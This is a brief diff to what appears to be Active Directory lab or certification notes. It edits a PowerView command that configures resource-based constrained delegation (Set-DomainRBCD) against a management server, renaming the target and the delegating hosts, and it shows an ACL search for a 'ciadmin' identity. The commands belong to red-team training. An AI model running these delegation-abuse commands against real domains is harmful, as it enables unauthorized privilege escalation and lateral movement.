@@ -26,7 +26,7 @@ Find-InterestingDomainACL | ?{$_.identityreferencename -match 'ciadmin'}
 ```
 
 ```powershell
-Set-DomainRBCD -Identity dcorp-mgmt -DelegateFrom 'dcorp-studentx$' -Verbose
+Set-DomainRBCD -Identity mgmtsrv.tech.corp -DelegateFrom 'studvm.tech.corp' -Verbose
 ```
 
 ```powershell
